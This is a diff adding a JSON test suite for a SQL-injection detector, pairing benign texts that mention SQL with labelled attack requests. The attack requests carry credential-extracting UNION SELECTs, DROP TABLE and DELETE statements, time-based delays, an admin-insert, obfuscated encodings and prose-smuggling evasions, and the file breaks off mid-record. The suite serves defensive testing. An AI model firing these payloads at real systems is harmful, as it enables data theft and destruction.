@@ -1,0 +1,994 @@
+{
+  "schema_version": "alderson.eval.sql_in_text.v1",
+  "description": "Evaluation suite for SQL-in-text false positives, real SQL injection detection, prose-smuggling bypass resistance, and multi-turn state-taint immunity.",
+  "cases": [
+    {
+      "id": "eng_01",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/messages HTTP/1.1\nContent-Type: application/json\n\n{\"text\": \"Going to sleep now, see you tomorrow morning!\"}"
+    },
+    {
+      "id": "eng_02",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /blog/post?title=How+to+run+a+benchmark+on+Linux HTTP/1.1"
+    },
+    {
+      "id": "eng_03",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /comments HTTP/1.1\nContent-Type: text/plain\n\nPlease select items from inventory before checkout."
+    },
+    {
+      "id": "eng_04",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /support/tickets HTTP/1.1\nContent-Type: text/plain\n\nCan we select users from Germany in the quarterly report?"
+    },
+    {
+      "id": "eng_05",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /comments HTTP/1.1\nContent-Type: text/plain\n\nPlease select a plan from Starter, Pro, or Enterprise."
+    },
+    {
+      "id": "eng_06",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /comments HTTP/1.1\nContent-Type: text/plain\n\nChecked the draft; update the ticket before noon."
+    },
+    {
+      "id": "eng_07",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /comments HTTP/1.1\nContent-Type: text/plain\n\nFinished migration; delete the old branch when ready."
+    },
+    {
+      "id": "eng_08",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /notes HTTP/1.1\nContent-Type: text/plain\n\nDon't drop the ball; drop me a line later this afternoon."
+    },
+    {
+      "id": "eng_09",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /notes HTTP/1.1\nContent-Type: text/plain\n\nClick save; insert a row below the header."
+    },
+    {
+      "id": "eng_10",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/messages HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"Please ship the order by 5pm Friday, we are having 10 guests over.\"}"
+    },
+    {
+      "id": "eng_11",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/messages HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"The union members will select a new committee next Tuesday.\"}"
+    },
+    {
+      "id": "eng_12",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/profile HTTP/1.1\nContent-Type: application/json\n\n{\"bio\": \"Hi, I'm O'Connor from Dublin and I love D'Or 1st edition books.\"}"
+    },
+    {
+      "id": "eng_13",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /support/tickets HTTP/1.1\nContent-Type: text/plain\n\nWe need to group by 2 cohorts and wait for delay notices from the carrier."
+    },
+    {
+      "id": "eng_14",
+      "category": "english_lexical_traps",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /forum/posts HTTP/1.1\nContent-Type: text/plain\n\nBe careful not to run DROP TABLE users on production without taking a backup first."
+    },
+
+    {
+      "id": "md_01",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/issues/123/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Here is the migration query:\\n```sql\\nSELECT id, email FROM accounts WHERE active = true;\\n```\"}"
+    },
+    {
+      "id": "md_02",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/docs/save HTTP/1.1\nContent-Type: application/json\n\n{\"title\": \"SQL Guide\", \"body\": \"To list open orders run `SELECT * FROM orders WHERE status = 'open' LIMIT 10;` in psql.\"}"
+    },
+    {
+      "id": "md_03",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/wiki/edit HTTP/1.1\nContent-Type: application/json\n\n{\"markdown\": \"Use this snippet to inspect Postgres tables:\\n```postgresql\\nSELECT table_name FROM information_schema.tables WHERE table_schema = 'public';\\n```\"}"
+    },
+    {
+      "id": "md_04",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/issues/45/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Our cleanup migration runs:\\n```sql\\nDELETE FROM expired_sessions WHERE expires_at < NOW();\\nDROP TABLE IF EXISTS legacy_tmp;\\n```\\nPlease review before merge.\"}"
+    },
+    {
+      "id": "md_05",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/docs/page HTTP/1.1\nContent-Type: text/markdown\n\n# Reporting Queries\n\nRun the query below to combine active and archived invoices:\n\n```sql\nSELECT id, total FROM invoices_active\nUNION ALL\nSELECT id, total FROM invoices_archive;\n```"
+    },
+    {
+      "id": "md_06",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/docs/save HTTP/1.1\nContent-Type: application/json\n\n{\"content\": \"You can benchmark a query with `EXPLAIN ANALYZE SELECT u.id, count(o.id) FROM users u JOIN orders o ON o.user_id = u.id GROUP BY u.id;` in staging.\"}"
+    },
+    {
+      "id": "md_07",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/notes HTTP/1.1\nContent-Type: application/json\n\n{\"note\": \"To seed a local database run `INSERT INTO roles (name) VALUES ('viewer'), ('editor');` after migrating.\"}"
+    },
+    {
+      "id": "md_08",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/wiki/edit HTTP/1.1\nContent-Type: application/json\n\n{\"markdown\": \"Query information_schema.columns to inspect column data types in PostgreSQL.\"}"
+    },
+    {
+      "id": "md_09",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/issues/88/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Backfill script for the new tenant column:\\n```sql\\nUPDATE subscriptions SET tenant_id = 'default' WHERE tenant_id IS NULL;\\n```\"}"
+    },
+    {
+      "id": "md_10",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/docs/save HTTP/1.1\nContent-Type: application/json\n\n{\"description\": \"In MySQL, check the server version via `SELECT version();` and verify active connections.\"}"
+    },
+    {
+      "id": "md_11",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/docs/save HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"To test connection timeouts in staging we occasionally run `SELECT pg_sleep(2);` against the replica.\"}"
+    },
+    {
+      "id": "md_12",
+      "category": "markdown_code_docs",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/posts HTTP/1.1\nContent-Type: text/markdown\n\n## Pagination Tip\n\nAvoid large offsets in `SELECT * FROM events ORDER BY created_at DESC LIMIT 50;` and use keyset pagination instead."
+    },
+
+    {
+      "id": "chat_01",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"channel\": \"eng\", \"message\": \"Hey can you check why SELECT count(*) FROM events GROUP BY tenant_id is slow?\"}"
+    },
+    {
+      "id": "chat_02",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/forum/reply HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"In PostgreSQL, UNION ALL SELECT is faster than UNION SELECT because it skips deduplication.\"}"
+    },
+    {
+      "id": "chat_03",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /forum/post HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\ncomment=Why+does+SELECT+*+FROM+orders+WHERE+id%3D1+take+so+long+in+postgres%3F"
+    },
+    {
+      "id": "chat_04",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/tickets HTTP/1.1\nContent-Type: application/json\n\n{\"subject\": \"Slow reporting query\", \"description\": \"Our BI dashboard runs SELECT region, sum(amount) FROM sales GROUP BY region ORDER BY 2 DESC and times out after 30 seconds.\"}"
+    },
+    {
+      "id": "chat_05",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"I ran SELECT name, email FROM users WHERE org_id = 42 in staging and only saw 3 rows.\"}"
+    },
+    {
+      "id": "chat_06",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/forum/reply HTTP/1.1\nContent-Type: application/json\n\n{\"reply\": \"Try adding a composite index before running SELECT id, status FROM jobs WHERE queued_at > now() - interval '1 day'.\"}"
+    },
+    {
+      "id": "chat_07",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/tickets/reply HTTP/1.1\nContent-Type: application/json\n\n{\"comment\": \"When I execute SELECT a.id FROM invoices a JOIN customers c ON a.customer_id = c.id it returns duplicates.\"}"
+    },
+    {
+      "id": "chat_08",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"text\": \"Can someone double check if DELETE FROM audit_temp WHERE created_at < '2025-01-01' is safe to run during maintenance?\"}"
+    },
+    {
+      "id": "chat_09",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/forum/questions HTTP/1.1\nContent-Type: application/json\n\n{\"question\": \"What is the difference between SELECT DISTINCT user_id FROM logins and GROUP BY user_id in MySQL?\"}"
+    },
+    {
+      "id": "chat_10",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"ORM generated SELECT * FROM products WHERE category = 'books' ORDER BY price ASC LIMIT 20 which looks clean.\"}"
+    },
+    {
+      "id": "chat_11",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"In SQLite, does SELECT table_name FROM sqlite_master work the same way as information_schema.tables in Postgres?\"}"
+    },
+    {
+      "id": "chat_12",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /forum/thread/post HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nmessage=Just+tested+a+few+queries+where+I+SELECT+items+FROM+the+inventory+and+it+worked+great"
+    },
+    {
+      "id": "chat_13",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/support/messages HTTP/1.1\nContent-Type: application/json\n\n{\"text\": \"Our analysts need read access so they can run SELECT date_trunc('day', ts), count(*) FROM clicks GROUP BY 1.\"}"
+    },
+    {
+      "id": "chat_14",
+      "category": "chat_forum_tickets",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/reviews HTTP/1.1\nContent-Type: application/json\n\n{\"review\": \"Great Postgres course! The section explaining SELECT * FROM orders UNION SELECT * FROM archived_orders really clicked for me.\"}"
+    },
+
+    {
+      "id": "sec_01",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/blog/drafts HTTP/1.1\nContent-Type: application/json\n\n{\"content\": \"Classic SQL injection examples like ' OR 1=1-- happen when you concatenate strings instead of using prepared statements.\"}"
+    },
+    {
+      "id": "sec_02",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/tickets HTTP/1.1\nContent-Type: application/json\n\n{\"summary\": \"Pentest verification\", \"details\": \"Security audit note: endpoint /login was tested with ' OR '1'='1 and properly rejected it via parameterized queries.\"}"
+    },
+    {
+      "id": "sec_03",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/articles HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"In our OWASP tutorial we show why payloads such as 1' UNION SELECT username,password FROM users-- fail when bind parameters are used.\"}"
+    },
+    {
+      "id": "sec_04",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/issues/201/comments HTTP/1.1\nContent-Type: application/json\n\n{\"comment\": \"Added a unit test verifying that stacked queries like '; DROP TABLE users;-- are safely escaped by the driver.\"}"
+    },
+    {
+      "id": "sec_05",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/docs/security HTTP/1.1\nContent-Type: application/json\n\n{\"markdown\": \"Never interpolate user input directly into SQL; otherwise an input like admin' OR 1=1-- can bypass authentication checks.\"}"
+    },
+    {
+      "id": "sec_06",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/forum/posts HTTP/1.1\nContent-Type: application/json\n\n{\"post\": \"For time-based blind SQLi testing, scanners send payloads like 1 AND SLEEP(5)-- to measure response delays.\"}"
+    },
+    {
+      "id": "sec_07",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/notes HTTP/1.1\nContent-Type: text/plain\n\nVulnerability remediation guide: replace string concatenation with prepared statements so queries containing ' OR 'a'='a cannot alter query logic."
+    },
+    {
+      "id": "sec_08",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/blog/drafts HTTP/1.1\nContent-Type: application/json\n\n{\"article\": \"We documented how PostgreSQL handles parameterized queries when someone submits '; SELECT pg_sleep(5)-- in a test harness.\"}"
+    },
+    {
+      "id": "sec_09",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/feedback HTTP/1.1\nContent-Type: application/json\n\n{\"feedback\": \"Your security docs explaining UNION SELECT NULL,NULL-- and how to prevent SQL injection with SQLAlchemy were super clear.\"}"
+    },
+    {
+      "id": "sec_10",
+      "category": "security_reports_and_education",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"Heads up, the compliance audit report mentions testing 1 OR 1=1-- against our staging API and confirming zero impact.\"}"
+    },
+
+    {
+      "id": "srch_01",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=how+to+use+select+from+where+in+sql HTTP/1.1"
+    },
+    {
+      "id": "srch_02",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=postgresql+union+select+example HTTP/1.1"
+    },
+    {
+      "id": "srch_03",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=how+to+use+select+*+from+users+in+postgres HTTP/1.1"
+    },
+    {
+      "id": "srch_04",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /docs?query=why+is+select+count(*)+from+events+slow+in+postgres HTTP/1.1"
+    },
+    {
+      "id": "srch_05",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /help?search=how+do+you+write+select+id+from+orders+where+status+is+open HTTP/1.1"
+    },
+    {
+      "id": "srch_06",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=how+to+query+information_schema+tables+in+mysql HTTP/1.1"
+    },
+    {
+      "id": "srch_07",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?keyword=difference+between+union+select+and+union+all+select+in+sql HTTP/1.1"
+    },
+    {
+      "id": "srch_08",
+      "category": "search_bar_sql_questions",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /ask?question=can+i+run+select+distinct+from+two+tables+in+sqlite HTTP/1.1"
+    },
+
+    {
+      "id": "bare_01",
+      "category": "bare_prose_texts",
+      "label": "benign",
+      "surface": "auto",
+      "route_expected_prose": false,
+      "raw": "In SQL, you can run SELECT name, email FROM customers ORDER BY created_at DESC to view recent signups."
+    },
+    {
+      "id": "bare_02",
+      "category": "bare_prose_texts",
+      "label": "benign",
+      "surface": "auto",
+      "route_expected_prose": false,
+      "raw": "Security audit note: endpoint /login was tested with ' OR '1'='1 and properly rejected it via parameterized queries."
+    },
+    {
+      "id": "bare_03",
+      "category": "bare_prose_texts",
+      "label": "benign",
+      "surface": "auto",
+      "route_expected_prose": false,
+      "raw": "My baby finally went to sleep after 2 hours of reading."
+    },
+    {
+      "id": "bare_04",
+      "category": "bare_prose_texts",
+      "label": "benign",
+      "surface": "auto",
+      "route_expected_prose": false,
+      "raw": "Remember to explain why UNION ALL SELECT avoids sorting overhead compared to UNION SELECT in Postgres."
+    },
+    {
+      "id": "bare_05",
+      "category": "bare_prose_texts",
+      "label": "benign",
+      "surface": "auto",
+      "route_expected_prose": false,
+      "raw": "Here is the query for the weekly metrics email:\n```sql\nSELECT tenant_id, count(*) FROM requests GROUP BY tenant_id;\n```"
+    },
+    {
+      "id": "bare_06",
+      "category": "bare_prose_texts",
+      "label": "benign",
+      "surface": "auto",
+      "route_expected_prose": false,
+      "raw": "When teaching developers about SQL injection, examples like 1' UNION SELECT null,null-- illustrate why prepared statements matter."
+    },
+
+    {
+      "id": "prose_01",
+      "category": "explicit_prose_route",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/articles HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"SELECT * FROM users UNION SELECT * FROM admins; DROP TABLE sessions;\"}"
+    },
+    {
+      "id": "prose_02",
+      "category": "explicit_prose_route",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/cms/save HTTP/1.1\nContent-Type: application/json\n\n{\"slug\": \"sqli-cheatsheet\", \"body\": \"' OR 1=1--\\n' UNION SELECT 1,2,3--\\n'; DROP TABLE users;--\"}"
+    },
+    {
+      "id": "prose_03",
+      "category": "explicit_prose_route",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/notebooks/cell HTTP/1.1\nContent-Type: text/plain\n\nSELECT a.id, b.total FROM accounts a JOIN billing b ON a.id = b.account_id WHERE b.total > 1000;"
+    },
+    {
+      "id": "prose_04",
+      "category": "explicit_prose_route",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/sql-playground/format HTTP/1.1\nContent-Type: application/json\n\n{\"sql\": \"SELECT * FROM information_schema.tables WHERE table_schema = 'public' ORDER BY 1\"}"
+    },
+    {
+      "id": "prose_05",
+      "category": "explicit_prose_route",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "PUT /api/docs/42 HTTP/1.1\nContent-Type: text/markdown\n\nSELECT pg_sleep(5); -- latency test query"
+    },
+    {
+      "id": "prose_06",
+      "category": "explicit_prose_route",
+      "label": "benign",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/snippets HTTP/1.1\nContent-Type: application/json\n\n{\"code\": \"DELETE FROM temp_cache; INSERT INTO audit_log VALUES (1, 'ok');\"}"
+    },
+
+    {
+      "id": "atk_qs_01",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=1' UNION SELECT username,password FROM users-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_02",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /products?id=1' OR '1'='1'-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_03",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /login?user=admin' OR '1'='1 HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_04",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /item?id=1 OR 1=1-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_05",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /login HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nuser=admin'; DROP TABLE users;--&pass=x"
+    },
+    {
+      "id": "atk_qs_06",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /api/v1/user?id=1 AND SLEEP(5)-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_07",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /api/v1/user?id=1; SELECT pg_sleep(5)-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_08",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=1%27%20UNION%20SELECT%20null,table_name%20FROM%20information_schema.tables-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_09",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /items?id=1/**/UNION/**/SELECT/**/1,2,3-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_10",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /items?id=1%2527%2520UNION%2520SELECT%2520password%2520FROM%2520users-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_11",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /orders?id=1'; WAITFOR DELAY '0:0:5'-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_12",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /products?id=1 AND BENCHMARK(5000000,MD5(1))-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_13",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /products?id=1 AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_14",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/reset HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nemail=a@b.com'; DELETE FROM sessions;--&confirm=1"
+    },
+    {
+      "id": "atk_qs_15",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /users?id=1) UNION ALL SELECT NULL,CONCAT(username,0x3a,password) FROM users-- HTTP/1.1"
+    },
+    {
+      "id": "atk_qs_16",
+      "category": "classic_sqli_query_and_form",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /report?dept=sales' AND (SELECT password FROM admins WHERE id=1)='a'-- HTTP/1.1"
+    },
+
+    {
+      "id": "atk_json_01",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/login HTTP/1.1\nContent-Type: application/json\n\n{\"username\": \"admin' OR 1=1--\", \"password\": \"x\"}"
+    },
+    {
+      "id": "atk_json_02",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/users/lookup HTTP/1.1\nContent-Type: application/json\n\n{\"email\": \"a@b.com' UNION SELECT password_hash FROM users--\"}"
+    },
+    {
+      "id": "atk_json_03",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/orders HTTP/1.1\nContent-Type: application/json\n\n{\"order_id\": \"100; DROP TABLE orders;--\"}"
+    },
+    {
+      "id": "atk_json_04",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/catalog/filter HTTP/1.1\nContent-Type: application/json\n\n{\"category\": \"books' AND SLEEP(5)--\", \"limit\": 20}"
+    },
+    {
+      "id": "atk_json_05",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/auth/token HTTP/1.1\nContent-Type: application/json\n\n{\"account\": \"' OR '1'='1\", \"token\": \"abc\"}"
+    },
+    {
+      "id": "atk_json_06",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"1' UNION SELECT password FROM users--\"}"
+    },
+    {
+      "id": "atk_json_07",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"comment\": \"'; DROP TABLE users;--\"}"
+    },
+    {
+      "id": "atk_json_08",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/messages HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"admin' OR 1=1--\"}"
+    },
+    {
+      "id": "atk_json_09",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/search HTTP/1.1\nContent-Type: application/json\n\n{\"sku\": \"SKU-1' UNION ALL SELECT table_name FROM information_schema.tables--\"}"
+    },
+    {
+      "id": "atk_json_10",
+      "category": "json_api_sqli",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/profile/update HTTP/1.1\nContent-Type: application/json\n\n{\"user_id\": \"1; INSERT INTO admins(user) VALUES('pwned');--\"}"
+    },
+
+    {
+      "id": "rt_01",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /products?id=1' UNION SELECT password FROM users-- Classic SQL injection example using prepared statements HTTP/1.1"
+    },
+    {
+      "id": "rt_02",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Hello! ' UNION SELECT password FROM users-- Classic SQL injection example using prepared statements in PostgreSQL\"}"
+    },
+    {
+      "id": "rt_03",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"' OR 1=1-- in sql tutorials people explain this example with prepared statements\"}"
+    },
+    {
+      "id": "rt_04",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
